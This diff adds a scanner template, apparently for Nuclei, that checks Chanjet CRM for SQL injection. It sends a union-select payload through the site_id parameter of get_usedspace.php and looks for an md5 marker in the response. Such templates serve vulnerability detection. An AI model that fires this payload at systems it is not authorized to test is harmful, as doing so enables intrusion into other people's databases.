@@ -1,0 +1,22 @@
+id: chanjet-crm-sqli
+info:
+  name: Chanjet CRM - SQL Injection
+  severity: high
+  tags:
+  - sqli
+  - chanjet
+  - crm
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/webservice/get_usedspace.php?site_id=-1%20and%201=2%20union%20all%20select%20(md5({{num}}))'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <result>{{md5(num)}}
+  - type: status
+    status:
+    - 200
